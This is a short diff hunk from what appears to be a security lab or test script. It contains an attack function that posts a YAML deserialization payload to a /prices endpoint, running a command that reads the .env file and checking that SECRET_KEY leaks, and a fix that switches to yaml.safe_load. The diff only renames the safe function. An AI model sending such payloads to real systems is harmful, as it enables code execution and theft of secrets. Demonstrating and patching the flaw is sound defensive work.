@@ -26,6 +26,6 @@ attack() {
   page /prices -d 'shoes: !!python/object/apply:subprocess.getoutput ["cat .env"]' | shows SECRET_KEY
 }
 
-safe() {
+safe_1() {
   sed -i 's/yaml.load(.*/yaml.safe_load(request.get_data())/' app.py
 }
